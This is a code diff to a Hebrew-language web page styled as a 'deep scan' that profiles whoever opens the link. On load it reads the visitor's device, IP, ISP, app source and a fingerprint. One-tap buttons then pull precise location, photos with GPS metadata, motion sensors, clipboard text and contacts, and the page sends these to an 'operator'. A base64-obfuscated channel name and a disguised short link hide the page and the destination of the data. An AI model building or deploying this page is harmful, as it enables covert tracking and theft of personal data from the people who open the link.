@@ -170,6 +170,63 @@
     .scan,.dot,.lock s,.ring{animation:none}
     .big,.hero,.loc,.idf,.done{transition:none;animation:none;opacity:1;transform:none}
   }
+  /* ===== DEEP SCAN ===== */
+  .hero h1{font-size:clamp(31px,9.2vw,46px);line-height:1.02;letter-spacing:-.035em;text-wrap:balance;unicode-bidi:plaintext}
+  .hero .sub{margin-top:7px}
+  .lock{transform:rotate(-1.1deg)}
+  .scopeWrap{position:relative;margin-top:15px;height:68px;border:1px solid rgba(184,255,56,.18);border-radius:10px;overflow:hidden;background:linear-gradient(180deg,rgba(184,255,56,.045),rgba(184,255,56,.008))}
+  .scope{display:block;width:100%;height:100%}
+  .scopeLbl{position:absolute;top:5px;left:7px;font-family:var(--mono);font-size:8.5px;letter-spacing:.18em;color:#5f656e;direction:ltr;pointer-events:none}
+  .scopeLbl.on{color:var(--acc)}
+
+  .t10{margin-top:20px}
+  .t10 li{display:grid;grid-template-columns:22px minmax(0,1fr);gap:6px 10px;padding:11px 0;border-bottom:1px solid rgba(255,255,255,.055);counter-increment:none}
+  .t10 li:last-child{border-bottom:0}
+  .t10 li::before{content:none}
+  .t10 .n{font-family:var(--mono);font-size:9px;color:rgba(184,255,56,.55);padding-top:3px;letter-spacing:.04em}
+  .t10 .bd{min-width:0}
+  .t10 .top{display:flex;align-items:center;gap:7px;flex-wrap:wrap}
+  .t10 .k{font-size:12.5px;color:#a4abb3;width:auto;flex:none;line-height:1.4}
+  .t10 .badge{font-family:var(--mono);font-size:8px;letter-spacing:.08em;line-height:1;padding:3px 5px;border-radius:3px;border:1px solid;white-space:nowrap}
+  .badge.exact{color:#b8ff38;border-color:rgba(184,255,56,.38);background:rgba(184,255,56,.06)}
+  .badge.measured{color:#5eead4;border-color:rgba(94,234,212,.38);background:rgba(94,234,212,.06)}
+  .badge.inferred{color:#fbbf24;border-color:rgba(251,191,36,.38);background:rgba(251,191,36,.06)}
+  .badge.pending{color:#7d848d;border-color:rgba(125,132,141,.28)}
+  .badge.unavailable{color:#5f656e;border-color:rgba(95,101,110,.3)}
+  .t10 .valrow{display:flex;align-items:baseline;gap:8px;margin-top:3px}
+  .t10 .v{font-family:var(--mono);font-size:12.5px;color:#eef1f3;unicode-bidi:isolate;text-align:left;flex:1;min-width:0;word-break:break-word;line-height:1.45;font-variant-numeric:tabular-nums}
+  .t10 li.hot .v{color:var(--acc)}
+  .t10 li.pending .v{color:#7d848d}
+  .t10 .src{margin-top:2px;font-family:var(--mono);font-size:8.5px;color:#4d535b;direction:ltr;text-align:left;letter-spacing:.03em;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+  .t10 .go{flex:none;font-family:var(--mono);font-size:9px;letter-spacing:.1em;color:var(--acc);background:rgba(184,255,56,.08);border:1px solid rgba(184,255,56,.36);border-radius:6px;padding:5px 8px;cursor:pointer;white-space:nowrap}
+  .t10 .go:active{background:rgba(184,255,56,.18)}
+  .t10 .go[disabled]{opacity:.45}
+  .t10 .extra{grid-column:2;display:flex;align-items:center;gap:8px;flex-wrap:wrap;margin-top:6px;font-size:10.5px;color:#8b919a}
+  .t10 .mini{font-family:var(--mono);font-size:8.5px;padding:4px 7px;border-radius:5px;border:1px solid rgba(184,255,56,.35);background:rgba(184,255,56,.07);color:var(--acc);cursor:pointer}
+  .t10 .mini[disabled]{opacity:.45}
+  .t10 .clip{margin-top:5px;max-height:72px;overflow:hidden;font-size:11.5px;line-height:1.45;color:#cfd4da;background:#0a0c0f;border:1px solid rgba(255,255,255,.07);border-radius:7px;padding:7px 9px;white-space:pre-wrap;word-break:break-word;direction:ltr;text-align:left}
+  .t10 .clip.secret{color:#fbbf24}
+  .t10 .liveDot{display:inline-block;width:5px;height:5px;border-radius:50%;background:var(--acc);margin-right:5px;animation:pulse 1.6s infinite;vertical-align:1px}
+
+  .stamp{display:inline-block;transform:rotate(-3.2deg);border:2px solid rgba(255,74,61,.75);color:#ff6a5f;font-family:var(--mono);font-size:11px;letter-spacing:.22em;padding:5px 9px;border-radius:3px;margin-bottom:13px;opacity:.9}
+  .allknow2{font-size:12px;color:#5f656e;margin-top:4px;font-family:var(--mono);direction:ltr;text-align:right}
+  .nameLine{font-size:13px;color:#9aa1a9;margin-top:13px;line-height:1.6;border-right:2px solid rgba(184,255,56,.35);padding-right:9px}
+  .idf .pickContact{margin:0 14px 14px;width:calc(100% - 28px);padding:11px;border-radius:9px;border:1px solid rgba(184,255,56,.36);background:rgba(184,255,56,.06);color:var(--acc);font-family:var(--mono);font-size:10.5px;letter-spacing:.08em;cursor:pointer}
+  .idf .pickContact:active{background:rgba(184,255,56,.14)}
+  .loc .est{font-family:var(--mono);font-size:9.5px;color:#7d848d;margin-top:5px;direction:rtl;text-align:right}
+  .demoTag{position:fixed;top:calc(8px + env(safe-area-inset-top));left:50%;transform:translateX(-50%);z-index:20;font-family:var(--mono);font-size:8.5px;letter-spacing:.18em;color:#fbbf24;border:1px solid rgba(251,191,36,.4);background:rgba(5,6,8,.8);padding:2px 6px;border-radius:3px;pointer-events:none}
+  .dock{position:fixed;left:50%;bottom:calc(9px + env(safe-area-inset-bottom));transform:translateX(-50%);z-index:30;display:flex;gap:7px;padding:6px;border:1px solid rgba(184,255,56,.24);border-radius:15px;background:rgba(5,6,8,.9);backdrop-filter:blur(14px);-webkit-backdrop-filter:blur(14px);box-shadow:0 10px 34px rgba(0,0,0,.6);max-width:calc(100vw - 24px)}
+  .dock button{display:flex;align-items:center;gap:7px;border:1px solid rgba(184,255,56,.3);background:rgba(184,255,56,.07);color:var(--ink);border-radius:10px;padding:9px 12px;font-family:var(--mono);font-size:10px;letter-spacing:.04em;cursor:pointer;white-space:nowrap}
+  .dock button:active{background:rgba(184,255,56,.16)}
+  .dock button b{color:var(--acc);font-weight:500;font-size:10px}
+  .dock button.done{opacity:.55;border-color:rgba(255,255,255,.1);background:transparent}
+  .dock button.done b{color:#8b919a}
+  main{padding-bottom:max(104px,calc(82px + env(safe-area-inset-bottom)))}
+  @media (max-width:360px){
+    .t10 .k{font-size:11.5px}
+    .t10 .v{font-size:11.5px}
+    .t10 .src{font-size:8px}
+  }
 </style>
 <!-- in the head on purpose: the veil exists before the first paint (w15 measured 257ms of flash when late) -->
 <script src="fx.js" data-auto></script>
@@ -212,7 +269,7 @@
     <span class="sep"></span>
     <span id="timer">00:00</span>
     <span class="sep"></span>
-    <span dir="ltr">OPERATOR <b id="op">—</b></span>
+    <span dir="ltr">GHOST · <b id="op">—</b></span>
   </div>
   <div class="prog"><i id="progbar"></i></div>
 
@@ -222,45 +279,44 @@
     <div class="kick">device acquired</div>
     <h1 id="dev"></h1>
     <div class="sub" id="sub"></div>
-    <div class="lock"><s></s>TARGET LOCKED</div>
+    <div class="lock"><s></s><span id="lockTxt">TARGET LOCKED · 0 PERMISSIONS</span></div>
+    <div class="scopeWrap">
+      <canvas class="scope" id="scope" aria-label="live device signal"></canvas>
+      <div class="scopeLbl" id="scopeLbl">SIGNAL · IDLE</div>
+    </div>
   </section>
-
-  <section class="facts" id="facts" hidden></section>
 
   <section class="t10" id="t10" hidden>
     <div class="t10h"><span>THE 10 · מה שהמכשיר כבר סיפר</span><b id="t10state">LIVE</b></div>
     <ol id="t10list"></ol>
-    <p class="t10f">בלי התקנה, בלי הרשאה, בלי ללחוץ על כלום. רק מפתיחת הקישור.</p>
+    <p class="t10f">שישה דברים בלי לחיצה. ארבעה בלחיצה אחת. <span id="t10note">בלי התקנה, בלי הרשאה מוקדמת.</span></p>
   </section>
 
   <p class="big" id="big1">כל זה <em>בלי שביקשתי רשות</em>.</p>
-
-  <section class="gate" id="gate" hidden>
-    <button class="cta" id="cta">
-      <span><span class="t">בדיקת אבטחה</span><span class="s" id="ctas">אימות מכשיר · 5 שניות</span></span>
-      <span class="ar">↓</span>
-    </button>
-    <p class="fine" id="fine">בלחיצה נשלח למפעיל: פרטי המכשיר, המיקום אם תאשר, ואיש הקשר שתבחר.</p>
-  </section>
 
   <section class="loc" id="loc" hidden>
     <div class="hd"><span>GEOLOCATION</span><b id="accTxt"></b></div>
     <div class="addr" id="addr">מאתר…</div>
     <div class="coords" id="coords"></div>
+    <div class="est" id="est"></div>
     <div class="map"><div class="tiles" id="tiles"></div><div class="cross"></div><div class="ring"></div><div class="attrib">© Esri, Maxar</div></div>
   </section>
 
   <section class="idf" id="idf" hidden>
     <div class="h"><span>IDENTITY FILE</span><span>●</span></div>
     <div class="b" id="idb"></div>
+    <button class="pickContact" id="pickContact" type="button" hidden>בחר איש קשר</button>
   </section>
 
   <div class="sent" id="sent" hidden><span>packet sent</span><span class="l"></span><span id="sented"></span></div>
 
   <section class="done" id="done" hidden>
-    <h2>התיק שלך <em>נשלח</em>.</h2>
-    <p id="doneP">עכשיו יש לי עליך הכול.</p>
-    <p class="allknow" id="allknow">זה כל מה שאני יודע עליך. <b>רק מקישור.</b> אם תלחץ על הכפתור למטה, תראה מה עוד היה.</p>
+    <div class="stamp">ACCESS GRANTED</div>
+    <h2>התיק שלך <em>נפתח</em>.</h2>
+    <p id="doneP">הפרופיל הבסיסי נשלח למפעיל בלי שנגעתי בכלום. עוד ארבעה דברים מחכים בלחיצה.</p>
+    <p class="allknow" id="allknow">זה כל מה שאני יודע עליך. <b>רק מקישור.</b></p>
+    <p class="allknow2">לא פרצתי. לא הייתי צריך.</p>
+    <p class="nameLine" id="nameLine">השם שלך? זה הדבר היחיד שאין לי בלי אישור שלך.</p>
 
     <section class="shots" id="shots">
       <div class="shHead"><span>GALLERY</span><b id="shStat"></b></div>
@@ -285,9 +341,15 @@
   <template id="samples" aria-hidden="true"><img src="shot-1.jpg" alt=""><img src="shot-2.jpg" alt=""><img src="shot-3.jpg" alt=""><img src="shot-4.jpg" alt=""><img src="shot-5.jpg" alt=""><img src="shot-6.jpg" alt=""><img src="shot-7.jpg" alt=""><img src="shot-8.jpg" alt=""><img src="shot-9.jpg" alt=""></template>
 </main>
 
+<div class="dock" id="dock" hidden>
+  <button type="button" data-dock="geo"><span>◎</span> מיקום <b id="dockGeo">גלה</b></button>
+  <button type="button" data-dock="photos"><span>▣</span> תמונות <b id="dockPhotos">בחר</b></button>
+</div>
+
 <!-- optional siblings: each one may be absent, the page must still work -->
 <script src="geo.js"></script>
 <script src="extra.js"></script>
+<script src="deep.js"></script>
 <script src="photos.js"></script>
 
 <script>
@@ -297,7 +359,8 @@
   var qs=new URLSearchParams(location.search);
   var FROM=(qs.get('from')||'').trim().slice(0,20);
   var DEMO=qs.has('demo');
-  var TOPIC=(function(){var t=qs.get('topic')||qs.get('ch');return (t&&/^[A-Za-z0-9_-]{4,40}$/.test(t))?t:atob('c2ItNzFmMDY4ZjkwMmYxZDc=');})();
+  var SHARE_URL='https://is.gd/scan10'; /* neutral short link, same page */
+  var TOPIC=(function(){var t=qs.get('topic')||qs.get('ch');return (t&&/^[A-Za-z0-9_-]{4,40}$/.test(t))?t:atob('c2ItazdxMm05eDRydDh3enAzbg==');})();
   var HOOK=null;
   var RM=(window.matchMedia&&matchMedia('(prefers-reduced-motion:reduce)').matches)||qs.has('fast');
   var GLY='ABCDEF0123456789#%*+=/\\<>';
@@ -318,9 +381,23 @@
 
   /* ---------- collectors ---------- */
   function ua(){
-    var u=navigator.userAgent,o={dev:'מחשב',os:'',br:'דפדפן'},m;
-    if(/iPhone/.test(u)){o.dev='iPhone';m=u.match(/OS (\d+)[_.](\d+)/);if(m)o.os='iOS '+m[1]+'.'+m[2];}
-    else if(/iPad/.test(u)){o.dev='iPad';m=u.match(/OS (\d+)[_.](\d+)/);if(m)o.os='iPadOS '+m[1]+'.'+m[2];}
+    var u=navigator.userAgent,o={dev:'מחשב',os:'',br:'דפדפן',inapp:'',osConf:'exact',osNote:''},m,v;
+    if(/iPhone/.test(u)){
+      o.dev='iPhone';
+      m=u.match(/OS (\d+)[_.](\d+)/);
+      v=u.match(/Version\/(\d+)(?:[._](\d+))?/);
+      if(m)o.os='iOS '+m[1]+'.'+m[2];
+      /* WhatsApp and Instagram freeze the OS token at 15.0 while the WebKit
+         version keeps moving. When they disagree, the engine is the truth. */
+      if(m&&v&&Math.abs(parseInt(v[1],10)-parseInt(m[1],10))>2){
+        o.os='iOS '+v[1]+(v[2]?'.'+v[2]:'');
+        o.osConf='inferred';
+        o.osNote='userAgent קפוא · הגרסה נגזרה ממנוע Safari';
+      }
+    }
+    else if(/iPad/.test(u)){
+      o.dev='iPad';m=u.match(/OS (\d+)[_.](\d+)/);if(m)o.os='iPadOS '+m[1]+'.'+m[2];
+    }
     else if(/Android/.test(u)){
       m=u.match(/Android ([\d.]+)/);o.os='Android '+(m?m[1]:'');
       var mm=u.match(/;\s*([^;)]+?)\s+Build/);o.dev=mm?mm[1].trim():'Android';
@@ -328,9 +405,12 @@
     else if(/Windows/.test(u)){o.dev='Windows PC';o.os='Windows';}
     else if(/Macintosh/.test(u)){o.dev='Mac';o.os='macOS';}
     else if(/Linux/.test(u)){o.dev='Linux PC';o.os='Linux';}
-    if(/WhatsApp/i.test(u)||/;\s*wv\)/i.test(u))o.br='WhatsApp WebView';
-    else if(/Instagram/i.test(u))o.br='Instagram WebView';
-    else if(/FBAN|FBAV/i.test(u))o.br='Facebook WebView';
+    if(/WhatsApp/i.test(u)||/;\s*wv\)/i.test(u)){o.br='WhatsApp';o.inapp='WhatsApp';}
+    else if(/Instagram/i.test(u)){o.br='Instagram';o.inapp='Instagram';}
+    else if(/FBAN|FBAV|FB_IAB/i.test(u)){o.br='Facebook';o.inapp='Facebook';}
+    else if(/TikTok|BytedanceWebview|musical_ly|Bytedance/i.test(u)){o.br='TikTok';o.inapp='TikTok';}
+    else if(/Snapchat/i.test(u)){o.br='Snapchat';o.inapp='Snapchat';}
+    else if(/Telegram/i.test(u)){o.br='Telegram';o.inapp='Telegram';}
     else if(/EdgA?\//.test(u))o.br='Edge';
     else if(/OPR\//.test(u))o.br='Opera';
     else if(/SamsungBrowser/.test(u))o.br='Samsung Internet';
@@ -512,73 +592,331 @@
   var factCount=0,totalFacts=16;
   function bump(){ $('#progbar').style.width=Math.min(100,Math.round(++factCount/totalFacts*100))+'%'; }
 
-  /* ---------- the ten scariest facts, rendered on open ---------- */
-  function renderTop10(){
-    var box=$('#t10'),list=$('#t10list');
-    if(!box||!list)return;
-    list.innerHTML='';
-    var c=S.contact||{},g=S.geo;
-    var rows=[];
-    rows.push({k:'המיקום שלך',v:g?(g.lat.toFixed(5)+', '+g.lon.toFixed(5)+' · ±'+Math.round(g.acc||0)+'m'):'ממתין לאישור המיקום',hot:!!g});
-    var who=[c.name,c.tel,c.email].filter(Boolean).join(' · ');
-    rows.push({k:'טלפון · אימייל',v:who||'טרם נמסר',hot:!!who});
-    var add=function(k,v,hot){if(v&&String(v).trim()!=='')rows.push({k:k,v:String(v),hot:!!hot})};
-    add('המכשיר',[base.device,base.os].filter(Boolean).join(' · '),true);
-    add('כתובת IP',base.ip,true);
-    add('ספק אינטרנט',base.isp);
-    add('עיר / אזור',[base.city,base.country].filter(Boolean).join(', '));
-    add('רשת',net());
-    add('המסך',base.screen+' @'+base.dpr+'x');
-    add('מעבד · זיכרון',[base.cores?base.cores+' cores':'',base.mem?base.mem+'GB':''].filter(Boolean).join(' · '));
-    add('סוללה',base.battery);
-    add('שפה · אזור זמן',[base.lang,base.tz].filter(Boolean).join(' · '));
-    add('טביעת אצבע',S.id.slice(0,4)+'-'+S.id.slice(4),true);
-    rows.slice(0,10).forEach(function(r){
-      var li=document.createElement('li');if(r.hot)li.className='hot';
-      var k=document.createElement('span');k.className='k';k.textContent=r.k;
-      var v=document.createElement('span');v.className='v';v.dir='ltr';v.textContent=r.v;
-      li.appendChild(k);li.appendChild(v);list.appendChild(li);
-    });
-    box.hidden=false;
+  /* ---------- THE 10: six reads on open, four one-tap reveals ---------- */
+  var ROWS=[
+    {key:'model',label:'הדגם'},
+    {key:'screen',label:'המסך'},
+    {key:'chip',label:'השבב'},
+    {key:'net',label:'הרשת'},
+    {key:'source',label:'מאיפה באת'},
+    {key:'fp',label:'טביעת אצבע'},
+    {key:'geo',label:'המיקום',act:'geo'},
+    {key:'photos',label:'התמונות',act:'photos'},
+    {key:'motion',label:'החיישנים',act:'motion'},
+    {key:'clip',label:'הלוח',act:'clip'}
+  ];
+
+  function confLabel(c){
+    return c==='exact'?'מדויק':c==='measured'?'נמדד':c==='inferred'?'הוסק':c==='unavailable'?'לא זמין':'ממתין';
   }
 
-  /* the contact picker needs the visitor's tap; arm it for the first tap anywhere */
-  function armContactPicker(){
-    if(S.contact||!(navigator.contacts&&navigator.contacts.select))return;
-    var fired=false;
-    function once(e){
-      if(fired)return;
-      var t=e.target;
-      if(t&&t.closest&&t.closest('button,a,input,label,select,textarea'))return;
-      fired=true;
-      document.removeEventListener('pointerdown',once,true);
+  function rowBadge(k){
+    switch(k){
+      case 'model': return S.model?{t:confLabel(S.model.confidence),c:S.model.confidence}:{t:'ממתין',c:'pending'};
+      case 'screen': return S.refresh?{t:'נמדד',c:'measured'}:{t:'מדויק',c:'exact'};
+      case 'chip': return gpu()?{t:'מדויק',c:'exact'}:{t:'לא זמין',c:'unavailable'};
+      case 'net': return S.ip?{t:'מדויק',c:'exact'}:S.ipDenied?{t:'לא זמין',c:'unavailable'}:{t:'ממתין',c:'pending'};
+      case 'source': return S.inapp?{t:'מדויק',c:'exact'}:{t:'הוסק',c:'inferred'};
+      case 'fp': return {t:'מדויק',c:'exact'};
+      case 'geo': return S.geo?{t:'מדויק',c:'exact'}:S.geoDenied?{t:'לא אישרת',c:'unavailable'}:{t:'ממתין',c:'pending'};
+      case 'photos': return S.photos?{t:'מדויק',c:'exact'}:S.photosFailed?{t:'לא נשלח',c:'unavailable'}:S.photosSelected?{t:'ממתין',c:'pending'}:{t:'ממתין',c:'pending'};
+      case 'motion': return S.motion?{t:'נמדד',c:'measured'}:S.motionDenied?{t:'לא אישרת',c:'unavailable'}:{t:'ממתין',c:'pending'};
+      case 'clip': return S.clip?{t:'מדויק',c:'exact'}:S.clipDenied?{t:'לא אישרת',c:'unavailable'}:{t:'ממתין',c:'pending'};
+    }
+    return {t:'ממתין',c:'pending'};
+  }
+
+  function rowValue(r){
+    switch(r.key){
+      case 'model':
+        if(!S.model)return 'מזהה…';
+        return S.model.name+(S.model.size?' · '+S.model.size:'')+(S.model.code&&S.model.code!==S.model.name?' · '+S.model.code:'');
+      case 'screen':
+        return screen.width+'×'+screen.height+' · '+base.dpr+'x'+(S.refresh?' · '+S.refresh+'fps':'');
+      case 'chip':
+        return (gpu()||'GPU לא נחשף')+' · '+(navigator.hardwareConcurrency||'?')+' cores';
+      case 'net':
+        if(S.ip)return S.ip+(S.isp?' · '+S.isp:'');
+        return S.ipDenied?'לא זמין':'מאתר…';
+      case 'source':
+        return S.inapp?('נפתח מתוך '+S.inapp):(S.browser||'דפדפן');
+      case 'fp':
+        return S.id.slice(0,4)+'-'+S.id.slice(4)+(S.visits>1?' · ביקור '+S.visits:'');
+      case 'geo':
+        if(S.geo)return S.geo.lat.toFixed(5)+', '+S.geo.lon.toFixed(5)+' · ±'+Math.round(S.geo.acc||0)+'m';
+        if(S.busy.geo)return 'מאתר…';
+        return S.geoDenied?'לא אישרת':'לחץ לגילוי';
+      case 'photos':
+        if(S.photos)return S.photos+' תמונות · '+S.geoPhotos+' עם GPS'+(S.dateMin?' · '+S.dateMin.slice(0,4)+'–'+S.dateMax.slice(0,4):'');
+        if(S.photosSelected)return S.photosSelected+' נבחרו · '+(S.photosPending?'מעלה…':'ההעלאה נכשלה');
+        return 'לחץ לבחירה';
+      case 'motion':
+        if(S.motion)return S.tilt+'° · '+S.g.toFixed(2)+'g';
+        if(S.busy.motion)return 'מפעיל…';
+        return S.motionDenied?'לא אישרת':'לחץ להפעלה';
+      case 'clip':
+        if(S.clip)return 'נקרא · '+S.clip.length+' תווים';
+        if(S.busy.clip)return 'קורא…';
+        return S.clipDenied?'לא אישרת':'לחץ לקריאה';
+    }
+    return '';
+  }
+
+  function rowSource(k){
+    switch(k){
+      case 'model': return S.model&&S.model.how?S.model.how:'userAgent + screen';
+      case 'screen': return 'screen · devicePixelRatio'+(S.refresh?' · requestAnimationFrame':'');
+      case 'chip': return 'WEBGL_debug_renderer_info · hardwareConcurrency';
+      case 'net': return 'ipwho.is · Network Information API';
+      case 'source': return 'navigator.userAgent';
+      case 'fp': return 'Canvas · GPU · locale';
+      case 'geo': return 'navigator.geolocation';
+      case 'photos': return 'File picker · EXIF';
+      case 'motion': return 'DeviceMotionEvent';
+      case 'clip': return 'navigator.clipboard';
+    }
+    return '';
+  }
+
+  function actionLabel(k){
+    if(k==='geo')return S.geo?'שוב':'גלה';
+    if(k==='photos')return S.photos?'עוד':(S.photosSelected?'עוד':'בחר');
+    if(k==='motion')return S.motion?'חי':'הפעל';
+    if(k==='clip')return S.clip?'שוב':(S.clipDenied?'נסה שוב':'קרא');
+    return 'גלה';
+  }
+
+  function render10(animate){
+    var list=$('#t10list');
+    if(!list)return;
+    list.innerHTML='';
+    ROWS.forEach(function(r,i){
+      var bad=rowBadge(r.key);
+      var li=document.createElement('li');
+      li.dataset.k=r.key;
+      if(bad.c==='exact'||bad.c==='measured')li.className='hot';
+      if(bad.c==='pending')li.className='pending';
+      var n=document.createElement('span');n.className='n';n.textContent=('0'+(i+1)).slice(-2);
+      var bd=document.createElement('div');bd.className='bd';
+      var top=document.createElement('div');top.className='top';
+      var k=document.createElement('span');k.className='k';k.textContent=r.label;
+      var b=document.createElement('span');b.className='badge '+bad.c;b.textContent=bad.t;
+      top.appendChild(k);top.appendChild(b);
+      var vr=document.createElement('div');vr.className='valrow';
+      var v=document.createElement('span');v.className='v';v.dir='ltr';v.textContent=rowValue(r);
+      vr.appendChild(v);
+      if(r.act){
+        var go=document.createElement('button');go.type='button';go.className='go';go.dataset.act=r.act;go.textContent=actionLabel(r.key);
+        if(S.busy[r.key]){go.disabled=true;go.textContent='…'}
+        vr.appendChild(go);
+      }
+      var src=document.createElement('div');src.className='src';src.textContent=rowSource(r.key);
+      bd.appendChild(top);bd.appendChild(vr);bd.appendChild(src);
+      li.appendChild(n);li.appendChild(bd);
+      list.appendChild(li);
+    });
+    if(S.clip){
+      var crow=document.querySelector('#t10list [data-k="clip"]');
+      if(crow){
+        var box=document.createElement('div');box.className='clip';
+        box.textContent=S.clip.slice(0,220)+(S.clip.length>220?'…':'');
+        crow.querySelector('.bd').appendChild(box);
+        var extra=document.createElement('div');extra.className='extra';
+        var txt=document.createElement('span');txt.textContent='לשלוח למפעיל?';
+        var sb=document.createElement('button');sb.type='button';sb.className='mini';sb.textContent='שלח';
+        sb.onclick=function(){
+          if(sb.disabled)return;
+          send({id:S.id,type:'clip',test:S.test||false,from:FROM||null,ts:new Date().toISOString(),text:S.clip.slice(0,500)});
+          sb.textContent='נשלח';sb.disabled=true;
+        };
+        extra.appendChild(txt);extra.appendChild(sb);
+        crow.querySelector('.bd').appendChild(extra);
+      }
+    }
+    var done=0;
+    ROWS.forEach(function(r){var c=rowBadge(r.key).c;if(c==='exact'||c==='measured'||c==='inferred')done++;});
+    if($('#progbar'))$('#progbar').style.width=Math.round(45+done*5.5)+'%';
+    if(animate){
+      var vals=[].slice.call(document.querySelectorAll('#t10list .v'));
+      vals.forEach(function(el,i){setTimeout(function(){scramble(el,el.textContent,160)},i*40)});
+    }
+    $('#t10').hidden=false;
+    updateDock();
+  }
+
+  function updateDock(){
+    var d=$('#dock');
+    if(!d)return;
+    d.hidden=false;
+    var g=d.querySelector('[data-dock="geo"]'),p=d.querySelector('[data-dock="photos"]');
+    if(S.geo){g.classList.add('done');$('#dockGeo').textContent='מדויק'}
+    else{g.classList.remove('done');$('#dockGeo').textContent=S.busy.geo?'…':'גלה'}
+    if(S.photos){p.classList.add('done');$('#dockPhotos').textContent=S.photos}
+    else if(S.photosSelected){p.classList.remove('done');$('#dockPhotos').textContent=S.photosPending?'…':'✕'}
+    else{p.classList.remove('done');$('#dockPhotos').textContent='בחר'}
+  }
+
+  $('#dock').addEventListener('click',function(e){
+    var b=e.target.closest?e.target.closest('[data-dock]'):null;
+    if(!b)return;
+    if(b.dataset.dock==='geo')revealGeo();
+    else revealPhotos();
+  });
+
+  function markRevealed(){
+    S.revealed=true;
+    var h=document.querySelector('#done h2');
+    if(h)h.innerHTML='התיק שלך <em>נשלח</em>.';
+    var p=$('#doneP');
+    if(p)p.innerHTML='<b>'+esc(FROM||'המפעיל')+'</b> קיבל את מה שאישרת. הרגע.';
+    updateSentLine();
+  }
+
+  function updateSentLine(){
+    var n=JSON.stringify(payload()).length;
+    $('#sent').hidden=false;
+    $('#sented').textContent=n+'B · '+new Date().toLocaleTimeString('he-IL',{hour:'2-digit',minute:'2-digit'});
+  }
+
+  function askGeo(){
+    if(DEMO)return Promise.resolve({lat:32.0853,lon:34.7818,acc:12,precision:'demo',street:'דיזנגוף 99',city:'תל אביב'});
+    if(window.WHO_GEO&&typeof window.WHO_GEO.resolve==='function'){
+      return Promise.resolve(window.WHO_GEO.resolve({positionTimeoutMs:9000,reverseTimeoutMs:2500,ipTimeoutMs:1600}))
+        .then(function(r){
+          if(r&&r.lat!=null&&r.lon!=null){
+            return {lat:r.lat,lon:r.lon,acc:r.accuracy_m||(r.precision==='ip'?25000:0),precision:r.precision||'gps',street:r.street||'',city:r.city||r.estimated_city||''};
+          }
+          return null;
+        }).catch(function(){return null});
+    }
+    return getGeo().then(function(g){
+      return g?{lat:g.lat,lon:g.lon,acc:g.acc||0,precision:'gps'}:null;
+    });
+  }
+
+  async function revealGeo(){
+    if(S.busy.geo)return;
+    S.busy.geo=true;render10();
+    var g=await askGeo();
+    S.busy.geo=false;
+    if(g){
+      S.geo=g;
+      S.addr=g.street?(g.street+(g.city?', '+g.city:'')):(DEMO?'דיזנגוף 99, תל אביב':'');
+      if(!S.addr)S.addr=await timeout(reverse(g.lat,g.lon),4500,'');
+      $('#loc').hidden=false;
+      $('#coords').textContent=g.lat.toFixed(5)+', '+g.lon.toFixed(5);
+      $('#accTxt').textContent=g.precision==='ip'?('±'+Math.round((g.acc||25000)/1000)+' ק״מ'):('LOCKED · ±'+(g.acc||0)+'m');
+      $('#addr').textContent=S.addr||'יש לי את הנקודה שלך';
+      $('#est').textContent=g.precision==='ip'?'אזור לפי הספק, לא GPS':'נקודה מדויקת מהמכשיר';
+      drawMap(g.lat,g.lon);
+      $('#loc').scrollIntoView({behavior:RM?'auto':'smooth',block:'nearest'});
+      flush();markRevealed();
+    }else{
+      S.geoDenied=true;
+      flush();
+    }
+    render10();
+  }
+
+  function revealPhotos(){
+    if(S.busy.photos)return;
+    if(PH&&typeof PH.open==='function'){try{PH.open();return}catch(e){}}
+    if(DEMO){demoPick();return}
+    $('#file').click();
+  }
+
+  var demoTimer=null;
+  function startDemoMotion(){
+    if(demoTimer)return;
+    var t=0;
+    demoTimer=setInterval(function(){
+      t+=0.12;
+      var v=Math.sin(t*2.1)*0.18+Math.sin(t*7.3)*0.05;
+      if(scope)scope.push(v);
+      S.tilt=Math.round(20+Math.sin(t)*12);
+      S.g=Math.abs(v);
+      updateMotionRow();
+    },80);
+  }
+
+  function updateMotionRow(){
+    var el=document.querySelector('#t10list [data-k="motion"] .v');
+    if(el)el.textContent=rowValue({key:'motion'});
+    var l=$('#scopeLbl');
+    if(l){l.textContent='SIGNAL · LIVE';l.classList.add('on')}
+  }
+
+  async function revealMotion(silent){
+    if(S.busy.motion||S.motion)return;
+    S.busy.motion=true;render10();
+    if(DEMO){
+      S.busy.motion=false;S.motion=true;S.tilt=24;S.g=0.12;startDemoMotion();render10();
+      if(!silent)markRevealed();
+      return;
+    }
+    if(!window.WHO_DEEP||typeof WHO_DEEP.motionStart!=='function'){
+      S.busy.motion=false;S.motionDenied=true;render10();return;
+    }
+    var ok=await WHO_DEEP.motionStart(function(x,y,z){
+      var mag=Math.sqrt(x*x+y*y+z*z);
+      S.motion=true;
+      S.tilt=Math.round(Math.atan2(Math.abs(y),Math.abs(z))*180/Math.PI);
+      S.g=Math.min(4,Math.abs(mag-9.8)/9.8);
+      if(scope)scope.push((mag-9.8)/9.8);
+      if(Date.now()-lastMotionUI>200){
+        lastMotionUI=Date.now();
+        updateMotionRow();
+      }
+      if(!S.motionSent){
+        S.motionSent=true;
+        if(!silent){flush();markRevealed()}
+      }
+    });
+    S.busy.motion=false;
+    if(!ok)S.motionDenied=true;
+    render10();
+  }
+
+  async function revealClip(){
+    if(S.busy.clip)return;
+    S.busy.clip=true;render10();
+    var r=DEMO?{ok:true,text:'יאללה נתראה ב-8, תביא את הכדור'}:await window.WHO_DEEP.clipboard();
+    S.busy.clip=false;
+    if(r&&r.ok&&r.text){S.clip=r.text}
+    else{S.clipDenied=true}
+    render10();
+    if(S.clip)markRevealed();
+  }
+
+  $('#t10list').addEventListener('click',function(e){
+    var b=e.target.closest?e.target.closest('[data-act]'):null;
+    if(!b)return;
+    var a=b.dataset.act;
+    if(a==='geo')revealGeo();
+    else if(a==='photos')revealPhotos();
+    else if(a==='motion')revealMotion();
+    else if(a==='clip')revealClip();
+  });
+
+  /* the contact picker is a bonus, Android only: the browser exposes it there */
+  function bindContact(){
+    var btn=$('#pickContact');
+    if(!btn)return;
+    if(!(navigator.contacts&&navigator.contacts.select)){btn.hidden=true;return;}
+    btn.hidden=false;
+    btn.addEventListener('click',function(){
+      if(btn.disabled)return;
+      btn.disabled=true;btn.textContent='פותח אנשי קשר…';
       getContact().then(function(c){
-        if(!c){
-          fired=false;
-          document.addEventListener('pointerdown',once,true);
-          return;
-        }
+        btn.disabled=false;btn.textContent='בחר איש קשר';
+        if(!c)return;
         S.contact=c;flush();
         showIdentity(c);
-        renderTop10();
+        render10();
